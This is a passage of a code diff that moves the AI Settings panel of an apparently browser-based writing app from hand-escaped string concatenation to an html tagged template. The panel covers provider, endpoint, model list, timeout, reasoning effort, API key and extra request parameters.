+      ${st.stt ? auds.map(a => html`<button type="button" class="btn sm" data-act="afa-stt" data-v="${a.id}">${IT("sttBtn", 0, { name: a.name.slice(0, 30) })}</button>`) : ""}
+      <button type="button" class="btn sm primary" data-act="afa-meet" ${st.ok ? "" : "disabled"}>${icH("spark")}${IT("meetBtn")}</button></div></details>`);
   });
   document.addEventListener("input", e => { if (e.target && e.target.id === "afaTx" && S.openId) TX()[S.openId] = e.target.value; });
   document.addEventListener("toggle", e => { const d = e.target; if (d && d.dataset && d.dataset.afaMeet) (S.ui.afaTxOpen = S.ui.afaTxOpen || {})[d.dataset.afaMeet] = d.open; }, true);
@@ -918,24 +924,24 @@
   /** The AI Settings section: status, provider, address, model, key (sealed on this device), timeout, effort, extra parameters, images. */
   function aiSettingsHTML() {
     const st = status(); const c = cfg();
-    let h = `<p class="afa-st ${st.ok ? "ok" : ""}" role="status"><strong>${esc(IT("stLabel"))}:</strong> ${esc(st.ok ? st.label : IT("unavailable"))}${st.ok ? "" : ` · ${esc(st.why)}`}</p>`;
-    h += `<p class="muted afa-small">${esc(IT("aiWhere"))}</p>`;
-    if (!webAllowed()) return h;
+    const h = [html`<p class="afa-st ${st.ok ? "ok" : ""}" role="status"><strong>${IT("stLabel")}:</strong> ${st.ok ? st.label : IT("unavailable")}${st.ok ? "" : ` · ${st.why}`}</p>`];
+    h.push(html`<p class="muted afa-small">${IT("aiWhere")}</p>`);
+    if (!webAllowed()) return String(html`${h}`);
     const def = defOf(c);
-    h += `<label class="switch"><input type="checkbox" data-act-change="afa-cfg" data-k="enabled" ${c.enabled ? "checked" : ""}><span>${esc(IT("useOwn"))}<div class="sub">${esc(IT("useOwnSub"))}</div></span></label>`;
+    h.push(html`<label class="switch"><input type="checkbox" data-act-change="afa-cfg" data-k="enabled" ${c.enabled ? "checked" : ""}><span>${IT("useOwn")}<div class="sub">${IT("useOwnSub")}</div></span></label>`);
     if (c.enabled) {
-      h += `<div class="fl-grid"><label>${esc(IT("provider"))}<select class="ctl" data-act-change="afa-cfg" data-k="provider"><option value="anthropic" ${c.provider !== "openai" && c.provider !== "gemini" ? "selected" : ""}>Anthropic</option><option value="openai" ${c.provider === "openai" ? "selected" : ""}>${esc(IT("openaiCompat"))}</option><option value="gemini" ${c.provider === "gemini" ? "selected" : ""}>Google Gemini</option></select></label>
-        <label>${esc(IT("baseUrl"))}<input class="ctl" type="url" data-act-change="afa-cfg" data-k="baseUrl" value="${esc(c.baseUrl)}" placeholder="${esc(def.baseUrl)}"></label>
-        <label>${esc(IT("model"))}<span class="hstack w9a-model"><input class="ctl" data-act-change="afa-cfg" data-k="model" value="${esc(c.model)}" placeholder="${esc(def.model || "model name")}" list="w9aModelList"><button type="button" class="btn sm" data-act="w9a-models" title="${esc(LX("w9a.modelsTip", "Ask the endpoint which models it offers"))}">${esc(LX("w9a.models", "Load models"))}</button></span>${AIS.models && AIS.models.length ? `<datalist id="w9aModelList">${AIS.models.map(m => `<option value="${esc(m)}">`).join("")}</datalist><select class="ctl" data-act-change="afa-cfg" data-k="model" aria-label="${esc(LX("w9a.pickModel", "Pick a model"))}"><option value="">${esc(LX("w9a.pickModelN", "{count, plural, one {# model available} other {# models available}}", { count: AIS.models.length }))}</option>${AIS.models.map(m => `<option value="${esc(m)}" ${c.model === m ? "selected" : ""}>${esc(m)}</option>`).join("")}</select>` : ""}</label>
-        <label>${esc(LX("w9a.timeout", "Request timeout"))}<select class="ctl" data-act-change="afa-cfg" data-k="timeout">${[30, 60, 120, 300].map(n => `<option value="${n}" ${+c.timeout === n ? "selected" : ""}>${esc(LX("w9a.seconds", "{n} seconds", { n }))}</option>`).join("")}</select></label>
-        <label>${esc(LX("w9a.effort", "Reasoning effort (thinking)"))}<select class="ctl" data-act-change="afa-cfg" data-k="effort">${[["", LX("w9a.effDef", "Provider default")], ["low", LX("w9a.effLow", "Low")], ["medium", LX("w9a.effMed", "Medium")], ["high", LX("w9a.effHigh", "High")]].map(([v, l]) => `<option value="${v}" ${(c.effort || "") === v ? "selected" : ""}>${esc(l)}</option>`).join("")}</select></label>
-        <label>${esc(IT("apiKey"))}<input class="ctl" type="password" autocomplete="off" id="afaKey" data-act-change="afa-key" placeholder="${esc(KS.has ? IT("keySaved") : IT("keyPh"))}"></label></div>
-        <label class="w9a-extra">${esc(LX("w9a.extra", "Extra request parameters (JSON)"))}<textarea class="ctl" rows="2" data-act-change="w9a-extra" placeholder='{"temperature": 0.2}' spellcheck="false">${esc(c.extra || "")}</textarea><span class="muted afa-small">${esc(AIS.extraErr || LX("w9a.extraSub", "Added to every chat request, for example a temperature or a provider option. Leave empty for none."))}</span></label>
-        <p class="muted afa-small">${esc(IT("keyNote"))}${KS.has ? ` <button type="button" class="btn sm" data-act="afa-key-clear">${esc(IT("keyClear"))}</button>` : ""}</p>`;
-      if (c.provider === "openai") h += `<label class="switch"><input type="checkbox" data-act-change="afa-cfg" data-k="images" ${c.images ? "checked" : ""}><span>${esc(IT("imgOn"))}<div class="sub">${esc(IT("imgSub"))}</div></span></label>${c.images ? `<label>${esc(IT("imgModel"))}<input class="ctl" data-act-change="afa-cfg" data-k="imageModel" value="${esc(c.imageModel)}" placeholder="gpt-image-1" style="max-width:240px"></label>` : ""}`;
-      h += `<div class="hstack"><button type="button" class="btn sm" data-act="afa-test">${esc(IT("test"))}</button><span class="muted afa-small" id="afaTestMsg">${esc(AIS.msg)}</span></div>`;
+      h.push(html`<div class="fl-grid"><label>${IT("provider")}<select class="ctl" data-act-change="afa-cfg" data-k="provider"><option value="anthropic" ${c.provider !== "openai" && c.provider !== "gemini" ? "selected" : ""}>Anthropic</option><option value="openai" ${c.provider === "openai" ? "selected" : ""}>${IT("openaiCompat")}</option><option value="gemini" ${c.provider === "gemini" ? "selected" : ""}>Google Gemini</option></select></label>
+        <label>${IT("baseUrl")}<input class="ctl" type="url" data-act-change="afa-cfg" data-k="baseUrl" value="${c.baseUrl}" placeholder="${def.baseUrl}"></label>
+        <label>${IT("model")}<span class="hstack w9a-model"><input class="ctl" data-act-change="afa-cfg" data-k="model" value="${c.model}" placeholder="${def.model || "model name"}" list="w9aModelList"><button type="button" class="btn sm" data-act="w9a-models" title="${LX("w9a.modelsTip", "Ask the endpoint which models it offers")}">${LX("w9a.models", "Load models")}</button></span>${AIS.models && AIS.models.length ? html`<datalist id="w9aModelList">${AIS.models.map(m => html`<option value="${m}">`)}</datalist><select class="ctl" data-act-change="afa-cfg" data-k="model" aria-label="${LX("w9a.pickModel", "Pick a model")}"><option value="">${LX("w9a.pickModelN", "{count, plural, one {# model available} other {# models available}}", { count: AIS.models.length })}</option>${AIS.models.map(m => html`<option value="${m}" ${c.model === m ? "selected" : ""}>${m}</option>`)}</select>` : ""}</label>
+        <label>${LX("w9a.timeout", "Request timeout")}<select class="ctl" data-act-change="afa-cfg" data-k="timeout">${[30, 60, 120, 300].map(n => html`<option value="${n}" ${+c.timeout === n ? "selected" : ""}>${LX("w9a.seconds", "{n} seconds", { n })}</option>`)}</select></label>
+        <label>${LX("w9a.effort", "Reasoning effort (thinking)")}<select class="ctl" data-act-change="afa-cfg" data-k="effort">${[["", LX("w9a.effDef", "Provider default")], ["low", LX("w9a.effLow", "Low")], ["medium", LX("w9a.effMed", "Medium")], ["high", LX("w9a.effHigh", "High")]].map(([v, l]) => html`<option value="${v}" ${(c.effort || "") === v ? "selected" : ""}>${l}</option>`)}</select></label>
+        <label>${IT("apiKey")}<input class="ctl" type="password" autocomplete="off" id="afaKey" data-act-change="afa-key" placeholder="${KS.has ? IT("keySaved") : IT("keyPh")}"></label></div>
+        <label class="w9a-extra">${LX("w9a.extra", "Extra request parameters (JSON)")}<textarea class="ctl" rows="2" data-act-change="w9a-extra" placeholder='{"temperature": 0.2}' spellcheck="false">${c.extra || ""}</textarea><span class="muted afa-small">${AIS.extraErr || LX("w9a.extraSub", "Added to every chat request, for example a temperature or a provider option. Leave empty for none.")}</span></label>
+        <p class="muted afa-small">${IT("keyNote")}${KS.has ? html` <button type="button" class="btn sm" data-act="afa-key-clear">${IT("keyClear")}</button>` : ""}</p>`);
+      if (c.provider === "openai") h.push(html`<label class="switch"><input type="checkbox" data-act-change="afa-cfg" data-k="images" ${c.images ? "checked" : ""}><span>${IT("imgOn")}<div class="sub">${IT("imgSub")}</div></span></label>${c.images ? html`<label>${IT("imgModel")}<input class="ctl" data-act-change="afa-cfg" data-k="imageModel" value="${c.imageModel}" placeholder="gpt-image-1" style="max-width:240px"></label>` : ""}`);
+      h.push(html`<div class="hstack"><button type="button" class="btn sm" data-act="afa-test">${IT("test")}</button><span class="muted afa-small" id="afaTestMsg">${AIS.msg}</span></div>`);
     }
-    return h;
+    return String(html`${h}`);
   }
   AiSwitch.set("writer:settings", aiSettingsHTML); // the Settings section "afa-ai" of js/settings/ai-switch.js
   ACT["afa-cfg"] = el => { const k = el.dataset.k; if (k === "model" && el.tagName === "SELECT" && !el.value) return; if (k === "provider") AIS.models = null; setCfg({ [k]: el.type === "checkbox" ? el.checked : k === "timeout" ? +el.value : el.value.trim() }); AIS.msg = ""; refreshSet(); };
